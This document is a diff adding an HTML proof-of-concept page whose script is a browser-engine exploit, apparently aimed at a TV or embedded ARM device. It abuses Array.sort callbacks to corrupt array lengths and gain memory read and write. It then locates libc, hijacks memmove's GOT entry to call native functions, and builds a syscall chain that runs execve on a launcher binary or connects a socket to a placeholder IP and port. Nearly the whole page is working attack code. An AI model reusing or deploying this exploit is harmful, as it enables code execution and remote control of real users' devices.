@@ -1,0 +1,292 @@
+<html>
+<head><meta charset="utf-8"><title>poc</title></head>
+<body style="background:#111;color:#0f0"><pre id="out">poc</pre>
+<script>
+(function(){
+  var ab = new ArrayBuffer(8), dv = new DataView(ab);
+  function u2d(low, hi) { dv.setUint32(0, hi); dv.setUint32(4, low); return dv.getFloat64(0); }
+  function raw(d) { dv.setFloat64(0, d); return ('00000000'+dv.getUint32(0).toString(16)).slice(-8) + ('00000000'+dv.getUint32(4).toString(16)).slice(-8); }
+  function rd(arr, off) { var idx = ((off >>> 3) & 0x1fffffff); var x = arr[idx]; if (typeof x !== 'number') return null; return raw(x); }
+  function hi(s) { return parseInt(s.slice(0,8),16) >>> 0; }
+  function lo(s) { return parseInt(s.slice(8,16),16) >>> 0; }
+  function hex(n) { return '0x' + (n>>>0).toString(16); }
+
+  var len = u2d(0x80000000, 0x80000000);
+  var N = 0x1000, IDX = 0x7ff;
+  var foo = new Array(N);
+  var o = {};
+  var state = 0;
+  var bar = [];
+  bar.x = 123;
+  bar[0] = 0.5;
+  o.toString = function() { if (!state) { state = 1; foo.push(12345); bar[IDX] = 0.5; } return "\uffff"; };
+  foo[0] = o;
+  for (var i = 1; i < N; i++) foo[i] = len;
+  try { foo.sort(); } catch (e) { return 'S13 THREW1 ' + String(e).slice(0,80); }
+  if ((bar.length >>> 0) !== 0x80000000) return 'S13 FAIL1';
+
+  var A = lo(rd(bar, -64));
+  foo[0x2002] = 1;
+  var foo2 = new Array(0x2000);
+  var o2 = {};
+  var state2 = 0;
+  o2.toString = function() { if (!state2) { state2 = 1; foo2.push(12345); bar2[0xfff] = 0.5; } return "\uffff"; };
+  foo2[0] = o2;
+  for (var j = 1; j < 0x2000; j++) foo2[j] = len;
+  var bar2 = [];
+  bar2.x = 456;
+  bar2[0] = 0.5;
+  foo[0x4006] = 1;
+  if (hi(rd(bar, -72)) !== A) return 'S13 NO_REUSE';
+  try { foo2.sort(); } catch (e) { return 'S13 THREW2 ' + String(e).slice(0,80); }
+  if ((bar2.length >>> 0) !== 0x80000000) return 'S13 FAIL2';
+
+  var E = (A + 72) >>> 0;
+  function mk(m) { try { var x = new XMLHttpRequest(); x.open('POST', '/__result', false); x.send(JSON.stringify({ type: 'result', value: 'S18M ' + m })); } catch (err) {} }
+  function rdA(addr) { return rd(bar2, ((addr - E) | 0)); }
+  function wr64(addr, low, high) { bar2[((addr - E) >>> 3) & 0x1fffffff] = u2d(low, high); }
+  function w32(addr) { var s = rdA((addr & ~7) >>> 0); if (!s) return -1; return ((addr & 4) ? hi(s) : lo(s)) >>> 0; }
+  function readStr(addr, max) {
+    var out = '', start = (addr & ~7) >>> 0, skip = (addr - start) >>> 0;
+    for (var k = 0; k < 32 && out.length < max; k++) {
+      var s = rdA(start + 8*k);
+      if (!s) { out += '?'; skip = 0; continue; }
+      var l = lo(s), h = hi(s), bytes = [];
+      for (var b = 0; b < 4; b++) bytes.push((l >>> (8*b)) & 0xff);
+      for (var b2 = 0; b2 < 4; b2++) bytes.push((h >>> (8*b2)) & 0xff);
+      for (var q = skip; q < 8; q++) {
+        skip = 0;
+        if (!bytes[q]) return out;
+        out += (bytes[q] >= 32 && bytes[q] < 127) ? String.fromCharCode(bytes[q]) : '.';
+        if (out.length >= max) return out;
+      }
+    }
+    return out;
+  }
+  function prevOf(b) { var s = rdA(b); if (!s) return -1; return hi(s); }
+
+  var Y = new Array(0x2000);
+  Y[0] = 0.5;
+  var b = A, n = 0;
+  while (n++ < 4000) { var p = prevOf(b); if (p === 0) break; if (p === -1 || p === b) return 'S13 NO_HEAD'; b = p; }
+  Y[0x10000000] = 1;
+  var B2 = prevOf(b);
+  if (!B2) return 'S13 NO_B2';
+  Y[0x10000000] = bar2;
+  var w1 = rdA(B2 + 40);
+  if (!w1) return 'S13 W1TAG';
+  var sparseMap = lo(w1);
+  var w2 = rdA(sparseMap);
+  if (!w2) return 'S13 W2TAG';
+  var mapStruct = lo(w2);
+  var cw = rdA(mapStruct + 40);
+  if (!cw) return 'S13 CW_TAG';
+  var classInfo = lo(cw);
+  var mw = rdA(classInfo + 56);
+  if (!mw) return 'S13 MW_TAG';
+  var P = (lo(mw) & ~1) >>> 0;
+
+  var base = 0, page = (P & ~0xfff) >>> 0;
+  for (var k2 = 0; k2 < 16384; k2++) {
+    var ww = rdA(page);
+    if (ww && lo(ww) === 0x464c457f) { base = page; break; }
+    if (page < 0x1000) break;
+    page = (page - 0x1000) >>> 0;
+  }
+  if (!base) return 'S13 NO_BASE';
+
+  function phdrInfo(baseAddr) {
+    var e_phoff = w32(baseAddr + 0x1c);
+    var e_phnum = w32(baseAddr + 0x2c) & 0xffff;
+    var dynAddr = 0;
+    for (var pi = 0; pi < e_phnum; pi++) {
+      var ph = (baseAddr + e_phoff + 32*pi) >>> 0;
+      if (w32(ph) === 2) dynAddr = (baseAddr + w32(ph + 8)) >>> 0;
+    }
+    return dynAddr;
+  }
+  function dynMap(dynAddr) {
+    var d = {};
+    for (var di = 0; di < 1024; di++) {
+      var t = w32(dynAddr + 8*di), v = w32(dynAddr + 8*di + 4);
+      if (t === 0) break;
+      if (d[t] === undefined) d[t] = v;
+    }
+    return d;
+  }
+  function findSymbol(symtab, strtab, idx) {
+    var stname = w32(symtab + 16*idx);
+    if (stname < 0 || stname >= 0x1000000) return null;
+    return readStr((strtab + stname) >>> 0, 40);
+  }
+
+  var dyn = dynMap(phdrInfo(base));
+  var strtab = dyn[5] >>> 0, symtab = dyn[6] >>> 0, jmprel = dyn[23] >>> 0, pltrelsz = dyn[2] || 0;
+
+  var libcPtr = 0, memmoveGot = 0, memcpyGot = 0;
+  var count = (pltrelsz / 8) >>> 0;
+  for (var r = 0; r < count && r < 4096; r++) {
+    var roff = w32(jmprel + 8*r);
+    var rinfo = w32(jmprel + 8*r + 4);
+    var symidx = (rinfo >>> 8) >>> 0;
+    var nm = findSymbol(symtab, strtab, symidx);
+    if (!nm) continue;
+    var gotAddr = (roff >= base) ? roff : (base + roff) >>> 0;
+    if (gotAddr < base || gotAddr >= (base + 0x2000000)) continue;
+    if (nm === 'memmove') memmoveGot = gotAddr;
+    if (nm === 'memcpy') memcpyGot = gotAddr;
+    if ((nm === 'memcmp' || nm === 'memcpy' || nm === 'strlen' || nm === 'malloc' || nm === 'free') && !libcPtr) {
+      var gv = rdA(gotAddr);
+      if (gv) { var cand = hi(gv); if (cand < base && cand > 0x10000000) libcPtr = cand; }
+    }
+  }
+  if (!libcPtr) return 'S13 NO_LIBCPTR';
+  if (!memmoveGot) return 'S13 NO_MEMMOVE';
+
+  var lbase = 0;
+  page = (libcPtr & ~0xfff) >>> 0;
+  for (var k3 = 0; k3 < 4096; k3++) {
+    var ww2 = rdA(page);
+    if (ww2 && lo(ww2) === 0x464c457f) { lbase = page; break; }
+    if (page < 0x1000) break;
+    page = (page - 0x1000) >>> 0;
+  }
+  if (!lbase) return 'S13 NO_LBASE';
+
+  var ldyn = dynMap(phdrInfo(lbase));
+  var lstrtab = ldyn[5] >>> 0, lsymtab = ldyn[6] >>> 0;
+  var nsyms = 0;
+  if (ldyn[4] !== undefined) nsyms = w32((ldyn[4] + 4) >>> 0);
+  if (!nsyms && ldyn[0x6ffffef5] !== undefined) {
+    var gaddr = ldyn[0x6ffffef5] >>> 0;
+    var nb = w32(gaddr), so = w32(gaddr + 4), bs = w32(gaddr + 8);
+    var bucketsOff = (gaddr + 16 + bs*4) >>> 0;
+    var chainsOff = (bucketsOff + nb*4) >>> 0;
+    nsyms = so;
+    for (var bi = 0; bi < nb && bi < 4096; bi++) {
+      var bv = w32(bucketsOff + 4*bi);
+      if (bv < so) continue;
+      var idx = bv, guard = 0;
+      while (guard++ < 100000) { var ch = w32(chainsOff + 4*(idx - so)); idx++; if (ch & 1) break; }
+      if (idx > nsyms) nsyms = idx;
+    }
+  }
+  if (!nsyms || nsyms > 20000) nsyms = 1200;
+
+  var symCache = {};
+  function sym(name) {
+    if (symCache[name] !== undefined) return symCache[name];
+    for (var si = 1; si < nsyms; si++) {
+      var nm = findSymbol(lsymtab, lstrtab, si);
+      if (nm === name) { symCache[name] = (lbase + w32(lsymtab + 16*si + 4)) >>> 0; return symCache[name]; }
+    }
+    symCache[name] = 0;
+    return 0;
+  }
+  var gw = rdA(memmoveGot);
+  if (!gw) return 'NC GOT_TAG';
+  var nextGot = hi(gw), oldMm = lo(gw);
+  var buf = new ArrayBuffer(8192);
+  var ta = new Uint8Array(buf, 0, 2048);
+  var src = new Uint8Array(buf, 2048, 2048);
+  function u32of(a, off) { return (a[off] | (a[off+1]<<8) | (a[off+2]<<16) | (a[off+3]<<24)) >>> 0; }
+  var probe = new Uint8Array(buf, 4096, 16);
+  for (var k = 0; k < 64; k++) ta[k] = 0;
+  ta[0] = 0x31; ta[1] = 0x32; ta[2] = 0x33; ta[3] = 0;
+  for (var k0 = 0; k0 < 16; k0++) probe[k0] = 0;
+  wr64(memmoveGot, sym('strtol'), nextGot);
+  try { ta.set(probe, 0); } finally { wr64(memmoveGot, oldMm, nextGot); }
+  var taAddr = ((u32of(probe, 0) - 3) >>> 0);
+
+  function putStr(p) { for (var k = 0; k < p.length && k < 1000; k++) ta[k] = p.charCodeAt(k) & 0xff; ta[Math.min(p.length,1000)] = 0; }
+  function dump(a, n) {
+    var hx = '', as = '';
+    for (var k = 0; k < n && k < a.length; k++) { var v = a[k]; hx += (v < 16 ? '0' : '') + v.toString(16); as += (v >= 32 && v < 127) ? String.fromCharCode(v) : '.'; }
+    return hx + ' | ' + as;
+  }
+  window.ncall = function(name, str, n) {
+    var fn = sym(name);
+    if (!fn) return 'NOSYM ' + name;
+    var nn = n || 64;
+    if (nn > src.length) nn = src.length;
+    putStr(str);
+    for (var k = 0; k < nn; k++) src[k] = 0;
+    wr64(memmoveGot, fn, nextGot);
+    try { ta.set(src, 0); } finally { wr64(memmoveGot, oldMm, nextGot); }
+    return name + '(' + str + ') @' + hex(fn) + ' -> ' + dump(src, nn);
+  };
+  window.nstat = function(p) { var r = window.ncall('stat', p, 64); var hx = (r.split(' -> ')[1] || ''); if (hx.length < 32 || hx.slice(0,32) === '00000000000000000000000000000000') return p + ' missing'; var mode = (parseInt(hx.substr(32,2),16)) | (parseInt(hx.substr(34,2),16)<<8); var sz = (parseInt(hx.substr(80,2),16)) | (parseInt(hx.substr(82,2),16)<<8) | (parseInt(hx.substr(84,2),16)<<16) | (parseInt(hx.substr(86,2),16)<<24); return p + ' mode=0' + (mode & 0xfff).toString(8) + ' type=' + ((mode >> 12) & 0xf).toString(16) + ' size=' + (sz >>> 0); };
+  window.nrl = function(p) { var r = window.ncall('readlink', p, 256); var hx = (r.split(' -> ')[1] || ''); var t = ''; for (var i = 0; i < 256; i += 2) { var c = parseInt(hx.substr(i,2),16); if (!c) break; t += String.fromCharCode(c); } return p + ' -> "' + t + '"'; };
+  window.__nc = { E: E, A: A, taAddr: taAddr, lbase: lbase, memmoveGot: memmoveGot, nextGot: nextGot, oldMm: oldMm, sym: sym, ta: ta, probe16: probe, src: src, wr64: wr64, rdA: rdA, bar2: bar2 };
+  window.rd32 = function(addr) { var s = rdA(addr); return s ? s : 'TAG'; };
+  window.wr32 = function(addr, low, high) { wr64(addr, low, high); return 'ok'; };
+  window.ncState = function() { return 'ta=' + hex(taAddr) + ' A=' + hex(A) + ' E=' + hex(E) + ' lbase=' + hex(lbase) + ' got=' + hex(memmoveGot) + ' next=' + hex(nextGot) + ' oldmm=' + hex(oldMm); };
+
+  var out = [window.ncState()];
+  out.push(window.ncall('stat', '/usr', 64));
+  out.push(window.ncall('readlink', '/proc/self/exe', 64));
+  return 'NC RESULT ' + out.join(' || ');
+})()
+
+</script>
+<script>
+setTimeout(function(){ try { location.href = "https://www.live.bbctvapps.co.uk/tap/sounds"; } catch (e) {} }, 20000);
+var __rr = (function(){
+  try {
+    var nc = window.__nc;
+    if (!nc) return 'NO __nc';
+    var ta = nc.ta, src = nc.src, probe = nc.probe16, wr64 = nc.wr64;
+    var got = nc.memmoveGot, next = nc.nextGot, old = nc.oldMm, sym = nc.sym, A = nc.A, lbase = nc.lbase, taAddr = nc.taAddr;
+    var sc = sym('setcontext'), readlinkFn = sym('readlink');
+    var POPA = ((lbase + 0x3002) >>> 0) | 1;
+    var POPNR = ((lbase + 0x959f8) >>> 0) | 1;
+    var SVC = ((lbase + 0x1e8e4) >>> 0) | 1;
+    if (!sc) return 'S322 NO_SC';
+    var PATH = (A + 0x3060) >>> 0, ARG0 = (A + 0x30a0) >>> 0;
+    var ARGV = (A + 0x3200) >>> 0, MSG2 = (A + 0x8300) >>> 0;
+    var SOCK2 = (A + 0x3320) >>> 0, C2 = (A + 0x6000) >>> 0;
+    wr64(MSG2, 0x4c494146, 0x00524944); // "FAILDIR"
+    function wstr(addr, s) {
+      for (var k = 0; k <= s.length; k += 8) {
+        var wl = 0, wh = 0;
+        for (var b = 0; b < 4; b++) {
+          wl |= (k + b < s.length ? s.charCodeAt(k + b) : 0) << (8*b);
+          wh |= (k + 4 + b < s.length ? s.charCodeAt(k + 4 + b) : 0) << (8*b);
+        }
+        wr64((addr + k) >>> 0, wl >>> 0, wh >>> 0);
+      }
+    }
+    wstr(PATH, '/pkg:/lib/launcher');
+    wstr(ARG0, 'launcher');
+    wr64(ARGV, ARG0, 0);
+    wr64(SOCK2, 0x__PORT_WORD__, 0x__IP_WORD__); wr64(SOCK2 + 8, 0, 0);
+    var words = [];
+    function w6(a,b,c,d,e,pc){ words.push(a>>>0,b>>>0,c>>>0,d>>>0,e>>>0,pc>>>0); }
+    // PC-free: execve(PATH=/pkg:/lib/launcher, ARGV, NULL) [via POPA]
+    w6(PATH, ARGV, 0, 0, 11, SVC); words.push(0, POPA);
+    // failure: socket(AF_INET, SOCK_STREAM, 0)
+    w6(2, 1, 0, 0, 281, SVC); words.push(0, POPNR);
+    // dup2(sock, 0)
+    w6(0, 0, 0, 0, 63, SVC); words.push(0, POPNR);
+    // connect(0, SOCK2, 16)
+    w6(SOCK2, 16, 0, 0, 283, SVC); words.push(0, POPNR);
+    // write(0, MSG2, 7)
+    w6(MSG2, 7, 0, 0, 4, SVC); words.push(0, POPA);
+    // exit(1)
+    w6(1, 0, 0, 0, 1, SVC); words.push(0, 0);
+    for (var wi = 0; wi < words.length; wi += 2) wr64((C2 + 4*wi) >>> 0, words[wi], words[wi+1] === undefined ? 0 : words[wi+1]);
+    for (var z2 = 0; z2 < 512; z2 += 8) wr64((taAddr + z2) >>> 0, 0, 0);
+    wr64((taAddr + 80) >>> 0, 0, C2);
+    wr64((taAddr + 88) >>> 0, POPA, old);
+    wr64(got, sc, next);
+    ta.set(probe, 0);
+    wr64(got, old, next);
+    return 'S322 FALLTHROUGH';
+  } catch (e) { return 'S322 ERR ' + String(e); }
+})()
+;
+if (typeof __rr === "string" && __rr.charAt(0) === "S") {
+  try { location.href = "https://www.live.bbctvapps.co.uk/tap/sounds"; } catch (e) {}
+}
+</script>
+</body></html>
